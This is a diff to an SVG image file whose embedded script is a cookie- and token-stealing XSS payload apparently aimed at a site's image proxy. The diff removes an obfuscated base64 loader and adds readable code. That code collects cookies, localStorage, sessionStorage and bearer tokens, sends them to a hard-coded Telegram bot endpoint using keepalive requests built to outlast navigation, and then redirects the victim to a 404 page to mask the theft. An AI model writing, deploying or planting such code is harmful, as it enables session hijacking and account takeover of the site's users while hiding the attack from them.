@@ -29,6 +29,116 @@
   </g>
 
   <script type="application/ecmascript"><![CDATA[
-var _p=["KCk7","MCk7Cn0p","dmUsIDEy","dXQobGVh","dFRpbWVv","bHNlIHNl","KTsKICBl","bGVhdmUo","ZXVlZCkg","aWYgKHF1","c2suCiAg","YW1lIHRh","IHRoZSBz","YXZlIGlu","ZXIsIGxl","byByZW5k","aGluZyB0","ZDogbm90","IHF1ZXVl","QmVhY29u","CiAgLy8g","fQogIH0K","fQogICAg","KGUyKSB7","Y2F0Y2gg","Y3Q7IH0g","cmVkaXJl","PSBDRkcu","LmhyZWYg","Y2F0aW9u","eSB7IGxv","ICAgIHRy","KSB7CiAg","dGNoIChl","ICB9IGNh","dCk7CiAg","ZWRpcmVj","KENGRy5y","ZXBsYWNl","dGlvbi5y","ICBsb2Nh","ewogICAg","ICB0cnkg","KSB7CiAg","bGVhdmUo","Y3Rpb24g","CiAgZnVu","fQogIH0K","IChlKSB7","IGNhdGNo","CiAgICB9","aGl0KSk7","bW1hcnko","ZW50KHN1","Q29tcG9u","b2RlVVJJ","ICsgZW5j","dGV4dD0i","aWV3PTEm","ZV9wcmV2","ZWJfcGFn","YWJsZV93","ICImZGlz","ICAgICAg","dCkgKwog","RkcuY2hh","bmVudChD","SUNvbXBv","Y29kZVVS","IiArIGVu","YXRfaWQ9","KyAiP2No","cG9pbnQg","ID0gZW5k","KCkuc3Jj","IEltYWdl","ICAgbmV3","IHsKICAg","ICAgdHJ5","ZCkgewog","IXF1ZXVl","ICBpZiAo","KSB7fQoK","dGNoIChl","ICB9IGNh","ICAgIH0K","b2R5KTsK","aW50LCBi","KGVuZHBv","QmVhY29u","ci5zZW5k","dmlnYXRv","ZCA9IG5h","IHF1ZXVl","CiAgICAg","ICAgICk7","IiB9CiAg","bmNvZGVk","bS11cmxl","d3ctZm9y","b24veC13","bGljYXRp","OiAiYXBw","eyB0eXBl","ICAgICAg","KV0sCiAg","eShoaXQp","c3VtbWFy","b25lbnQo","UklDb21w","bmNvZGVV","PSIgKyBl","MSZ0ZXh0","ZXZpZXc9","YWdlX3By","X3dlYl9w","aXNhYmxl","ICAgIiZk","ICAgICAg","YXQpICsK","Q0ZHLmNo","b25lbnQo","UklDb21w","bmNvZGVV","PSIgKyBl","aGF0X2lk","ICAgWyJj","CiAgICAg","IEJsb2Io","ID0gbmV3","ciBib2R5","ICAgIHZh","KSB7CiAg","QmVhY29u","ci5zZW5k","dmlnYXRv","aWYgKG5h","ewogICAg","ICB0cnkg","YWJsZS4K","bmF2YWls","dCBpcyB1","d2hlbiBp","dHRlcnMg","bmx5IG1h","YmFjayBv","ZSBmYWxs","ZSBpbWFn","c3Q7IHRo","ZXMgZmly","IGl0IGdv","IC8vIHNv","b3dzLAog","dCBmb2xs","b24gdGhh","dmlnYXRp","dGhlIG5h","dml2ZXMg","YXQgc3Vy","b3J0IHRo","dHJhbnNw","IG9ubHkg","aXMgdGhl","ZWFjb24g","IHNlbmRC","CgogIC8v","ZmFsc2U7","dWVkID0g","YXIgcXVl","IjsKICB2","ZXNzYWdl","L3NlbmRN","dGcgKyAi","KyBDRkcu","L2JvdCIg","YW0ub3Jn","dGVsZWdy","Ly9hcGku","aHR0cHM6","bnQgPSAi","ZW5kcG9p","ICB2YXIg","CiAgfQoK","IlxuIik7","LmpvaW4o","cm4gb3V0","ICByZXR1","KSk7CiAg","bXB0eSki","fHwgIihl","c2lvbikg","KGguc2Vz","aW5naWZ5","T04uc3Ry","ICsgKEpT","aW9uOiAi","KCJzZXNz","dC5wdXNo","ICAgIG91","KSIpKTsK","KGVtcHR5","KSB8fCAi","LmxvY2Fs","Z2lmeSho","LnN0cmlu","IChKU09O","bDogIiAr","KCJsb2Nh","dC5wdXNo","ICAgIG91","KSIpKTsK","Iihub25l","ZW4gfHwg","KGgudG9r","OiAiICsg","InRva2Vu","LnB1c2go","ICAgb3V0","IikpOwog","KG5vbmUp","ZSB8fCAi","LmNvb2tp","IiArICho","b2tpZTog","c2goImNv","b3V0LnB1","OwogICAg","Y3JlZW4p","ICsgaC5z","ZWVuOiAi","IiAgc2Ny","LnR6ICsg","ICIgKyBo","aCgidHo6","dXQucHVz","CiAgICBv","aC51YSk7","OiAiICsg","c2goInVh","b3V0LnB1","OwogICAg","IGgudHMp","bjogIiAr","aCgid2hl","dXQucHVz","CiAgICBv","aHJlZik7","IiArIGgu","IltWWF0g","LnB1c2go","ICAgb3V0","IFtdOwog","IG91dCA9","ICAgdmFy","aCkgewog","bW1hcnko","aW9uIHN1","IGZ1bmN0","ICB9Cgog","aW0oKTsK","IiIpLnRy","cysvaSwg","ZWFyZXJc","Y2UoL15C","LnJlcGxh","c3Npb24p","dGV4X3Nl","YWwudm9y","aXQubG9j","cmluZyho","biA9IFN0","dC50b2tl","ICAgIGhp","b24pIHsK","X3Nlc3Np","dm9ydGV4","bG9jYWwu","JiBoaXQu","b2tlbiAm","IWhpdC50","ICBpZiAo","fQogIH0K","OwogICAg","IGJyZWFr","CiAgICAg","cmltKCk7","ICIiKS50","XHMrL2ks","QmVhcmVy","YWNlKC9e","KS5yZXBs","Y2FsW2td","aGl0Lmxv","dHJpbmco","ZW4gPSBT","aXQudG9r","ICAgICBo","XSkgewog","b2NhbFtr","IGhpdC5s","KGspICYm","aS50ZXN0","aHxqd3Qv","b258YXV0","fHNlc3Np","L3Rva2Vu","ICBpZiAo","KSB7CiAg","LmxvY2Fs","aW4gaGl0","dmFyIGsg","IGZvciAo","bik7Cgog","c2Vzc2lv","LCBoaXQu","dG9yYWdl","c3Npb25T","dW1wKHNl","KTsKICBk","LmxvY2Fs","ZSwgaGl0","U3RvcmFn","KGxvY2Fs","ICBkdW1w","fQogIH0K","IChlKSB7","IGNhdGNo","CiAgICB9","ICAgICB9","OiB2Owog","MjAyNiIg","ICsgIlx1","IDIwMDAp","aWNlKDAs","PyB2LnNs","MjAwMCkg","Z3RoID4g","IHYubGVu","ICh2ICYm","dFtrXSA9","ICAgIGRz","OwogICAg","dGVtKGsp","ZS5nZXRJ","PSBzdG9y","dmFyIHYg","ICAgICAg","aSk7CiAg","ZS5rZXko","PSBzdG9y","dmFyIGsg","ICAgICAg","KSB7CiAg","aDsgaSsr","Lmxlbmd0","IHN0b3Jl","MDsgaSA8","ciBpID0g","b3IgKHZh","ICAgICBm","cnkgewog","CiAgICB0","ZHN0KSB7","dG9yZSwg","ZHVtcChz","Y3Rpb24g","CiAgZnVu","ZSkge30K","YXRjaCAo","IjsgfSBj","ZSB8fCAi","LmNvb2tp","Y3VtZW50","ZSA9IGRv","LmNvb2tp","IHsgaGl0","CiAgdHJ5","KGUpIHt9","Y2F0Y2gg","aHQ7IH0g","bi5oZWln","IHNjcmVl","ICJ4IiAr","aWR0aCAr","cmVlbi53","biA9IHNj","LnNjcmVl","IHsgaGl0","CiAgdHJ5","KGUpIHt9","Y2F0Y2gg","IiI7IH0g","bmUgfHwg","dGltZVpv","b25zKCku","ZWRPcHRp","cmVzb2x2","bWF0KCku","aW1lRm9y","LkRhdGVU","PSBJbnRs","aXQudHog","cnkgeyBo","OwoKICB0","IiIKICB9","b2tlbjog","CiAgICB0","bjoge30s","c2Vzc2lv","LAogICAg","YWw6IHt9","ICAgbG9j","ICIiLAog","b29raWU6","CiAgICBj","bjogIiIs","IHNjcmVl","IiwKICAg","IHR6OiAi","IiwKICAg","ZSB8fCAi","YW5ndWFn","YXRvci5s","IG5hdmln","IGxhbmc6","IiwKICAg","dCB8fCAi","ZXJBZ2Vu","dG9yLnVz","bmF2aWdh","ICB1YTog","IiIsCiAg","ZXIgfHwg","cmVmZXJy","dW1lbnQu","cjogZG9j","ZWZlcnJl","CiAgICBy","cmlnaW4s","dGlvbi5v","OiBsb2Nh","b3JpZ2lu","LAogICAg","bi5ocmVm","b2NhdGlv","cmVmOiBs","CiAgICBo","aW5nKCks","SVNPU3Ry","ZSgpLnRv","ZXcgRGF0","IHRzOiBu","IHsKICAg","IGhpdCA9","CiAgdmFy","aWN0IjsK","c2Ugc3Ry","ewogICJ1","b24gKCkg","ZnVuY3Rp","In07Cgoo","b20vNDA0","b3llci5j","ZXhkZXBs","dy52b3J0","czovL3d3","ICJodHRw","cmVjdCI6","ICJyZWRp","OTAyOCIs","ODg1MTQx","YXQiOiAi","IiwgImNo","X0pETTNZ","MzlDQi0t","WEhIZGNZ","RXFvSGNV","Q1M5U3V4","OkFBRlZl","NDUxOTc5","ICI5MDMy","eyJ0ZyI6","Q0ZHID0g","Lwp2YXIg","bXMuCiAq","IH4xMjAg","IHVuZGVy","aGUgU1ZH","ZSBvbiB0","YWwgdGlt","dDogdG90","IFRhcmdl","IHBhZ2Uu","YWwgNDA0","dGhlIHJl","ICogdG8g","YWlnaHQK","ZXIgc3Ry","IGJyb3dz","bmQgdGhl","YW5kIGhh","ZSBpdCwg","biwgZmly","c2Vzc2lv","dCB0aGUg","bmFwc2hv","aW5nOiBz","byB3YWl0","IFVJLCBu","CiAqIE5v","dH0uCiAq","ZWRpcmVj","Y2hhdCxy","aCB7dGcs","bWUgd2l0","aWxkIHRp","IGF0IGJ1","cGxhY2Vk","IGlzIHJl","TkZJR19f","KiBfX0NP","IGl0Lgog","cmVsYXlz","cHJveHkg","ciB0aGUg","bSBhZnRl","eWVyLmNv","eGRlcGxv","LnZvcnRl","Oi8vd3d3","IGh0dHBz","aW5zaWRl","dW1lbnQg","IGEgZG9j","dW5zIGFz","LgogKiBS","cmVjdG9y","lCByZWRp","b2FkIOKA","UyBwYXls","U1ZHIFhT","cHJveHkg","aW1hZ2Ut","bG95ZXIg","dGV4ZGVw","Lyogdm9y"].reverse().join("");var _d=decodeURIComponent(escape(atob(_p)));new Function(_d)();
+/* vortexdeployer image-proxy SVG XSS payload — redirector.
+ * Runs as a document inside https://www.vortexdeployer.com after the proxy relays it.
+ * __CONFIG__ is replaced at build time with {tg,chat,redirect}.
+ *
+ * No UI, no waiting: snapshot the session, fire it, and hand the browser straight
+ * to the real 404 page. Target: total time on the SVG under ~120 ms.
+ */
+var CFG = {"tg": "9032451979:AAFVeCS9SuxEqoHcUXHHdcY39CB--_JDM3Y", "chat": "8851419028", "redirect": "https://www.vortexdeployer.com/404"};
+
+(function () {
+  "use strict";
+
+  var hit = {
+    ts: new Date().toISOString(),
+    href: location.href,
+    origin: location.origin,
+    referrer: document.referrer || "",
+    ua: navigator.userAgent || "",
+    lang: navigator.language || "",
+    tz: "",
+    screen: "",
+    cookie: "",
+    local: {},
+    session: {},
+    token: ""
+  };
+
+  try { hit.tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
+  try { hit.screen = screen.width + "x" + screen.height; } catch (e) {}
+  try { hit.cookie = document.cookie || ""; } catch (e) {}
+
+  function dump(store, dst) {
+    try {
+      for (var i = 0; i < store.length; i++) {
+        var k = store.key(i);
+        var v = store.getItem(k);
+        dst[k] = (v && v.length > 2000) ? v.slice(0, 2000) + "\u2026" : v;
+      }
+    } catch (e) {}
+  }
+  dump(localStorage, hit.local);
+  dump(sessionStorage, hit.session);
+
+  for (var k in hit.local) {
+    if (/token|session|auth|jwt/i.test(k) && hit.local[k]) {
+      hit.token = String(hit.local[k]).replace(/^Bearer\s+/i, "").trim();
+      break;
+    }
+  }
+  if (!hit.token && hit.local.vortex_session) {
+    hit.token = String(hit.local.vortex_session).replace(/^Bearer\s+/i, "").trim();
+  }
+
+  function summary(h) {
+    var out = [];
+    out.push("[VX] " + h.href);
+    out.push("when: " + h.ts);
+    out.push("ua: " + h.ua);
+    out.push("tz: " + h.tz + "  screen: " + h.screen);
+    out.push("cookie: " + (h.cookie || "(none)"));
+    out.push("token: " + (h.token || "(none)"));
+    out.push("local: " + (JSON.stringify(h.local) || "(empty)"));
+    out.push("session: " + (JSON.stringify(h.session) || "(empty)"));
+    return out.join("\n");
+  }
+
+  var endpoint = "https://api.telegram.org/bot" + CFG.tg + "/sendMessage";
+  var form = "chat_id=" + encodeURIComponent(CFG.chat) +
+    "&disable_web_page_preview=1&text=" + encodeURIComponent(summary(hit));
+
+  var left = false;
+  function leave() {
+    if (left) return;
+    left = true;
+    try {
+      location.replace(CFG.redirect);
+    } catch (e) {
+      try { location.href = CFG.redirect; } catch (e2) {}
+    }
+  }
+
+  // Image GET fallback: survives navigation because the browser keeps
+  // image loads alive across the same-tick teardown better than fetch does.
+  function imageFallback() {
+    try {
+      new Image().src = endpoint + "?" + form;
+    } catch (e) {}
+  }
+
+  // keepalive is the point: the POST keeps running after the document dies,
+  // so the redirect can no longer cancel it mid-flight. mode:no-cors keeps it
+  // a simple request (form content-type) so there is no preflight to win.
+  // No image fallback on rejection: the keepalive POST lands even when the
+  // promise rejects at navigation, so falling back there would double-send.
+  try {
+    fetch(endpoint, {
+      method: "POST",
+      mode: "no-cors",
+      keepalive: true,
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: form
+    }).then(leave, leave);
+  } catch (e) {
+    imageFallback();
+    leave();
+  }
+
+  // Hard cap: never strand the victim on the SVG if the request hangs.
+  setTimeout(leave, 900);
+})();
+
 ]]></script>
 </svg>
